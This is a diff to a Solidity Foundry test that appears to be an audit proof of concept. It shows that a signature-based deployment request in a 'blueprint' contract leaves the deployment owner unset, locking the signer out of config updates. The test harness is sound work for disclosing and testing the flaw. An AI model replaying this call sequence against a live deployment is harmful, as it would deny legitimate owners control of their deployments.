@@ -3,54 +3,52 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_293_L01_r1 is ExhibitHarness {
-    uint256 constant PK = 0xA11CE;
-
     function exploit() internal override {
-        address signer = vm.addr(PK);
         _impact("token_decimals", 18);
 
-        // Normal protocol setup: enable payment token
+        uint256 signerPk = 0xA11CE;
+        address signer = vm.addr(signerPk);
+        address relayer = address(0xBEEF);
+        address worker = address(0xCAFE);
+
+        _victim(signer);
+        _attacker(relayer);
+        _protocol(address(blueprint));
+
         blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
 
-        // --- Before: normal request via createAgentWithToken sets deploymentOwners ---
-        bytes32 projectId1 = keccak256("project1");
-        vm.prank(signer);
-        bytes32 req1 = blueprint.createAgentWithToken(
-            projectId1, "proposal1", dummyAddress, "server1", address(mockToken)
-        );
-        vm.prank(workerAddress);
-        blueprint.submitDeploymentRequest(projectId1, req1);
+        bytes32 pid = bytes32(uint256(0x1234));
+        string memory proposal = "base64Proposal";
+        string memory serverURL = "app.crestal.network";
 
-        bytes memory data1 = abi.encodeWithSignature(
-            "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
-            address(mockToken), projectId1, req1, "config1"
-        );
-        vm.prank(signer);
-        bool okBefore = _probe("updateConfig", address(blueprint), data1);
-        assertTrue(okBefore, "normal update should succeed");
-
-        // --- Attack: WithSig request leaves deploymentOwners[requestID] == 0 ---
-        bytes32 projectId2 = keccak256("project2");
-        string memory proposal2 = "proposal2";
-        string memory server2 = "server2";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId2, proposal2, server2);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, serverURL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(signerPk, digest);
         bytes memory sig = abi.encodePacked(r, s, v);
 
-        address relayer = address(0xBEEF);
         vm.prank(relayer);
-        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequestWithSig(
-            projectId2, proposal2, server2, sig
-        );
-        vm.prank(workerAddress);
-        blueprint.submitDeploymentRequest(projectId2, req2);
+        blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, serverURL, sig);
 
-        bytes memory data2 = abi.encodeWithSignature(
-            "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
-            address(mockToken), projectId2, req2, "config2"
-        );
+        bytes32 requestID = blueprint.getLatestDeploymentRequestID(signer);
+
+        vm.prank(worker);
+        blueprint.submitDeploymentRequest(pid, requestID);
+
+        mockToken.mint(signer, 1000e18);
         vm.prank(signer);
-        bool okAfter = _probe("updateConfig", address(blueprint), data2);
-        assertFalse(okAfter, "WithSig request update should revert");
+        mockToken.approve(address(blueprint), 1000e18);
+
+        vm.prank(signer);
+        (bool ok,) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
+                address(mockToken),
+                pid,
+                requestID,
+                "updatedConfig"
+            )
+        );
+
+        assertFalse(ok, "signer should be unable to update due to unset deploymentOwners");
     }
 }
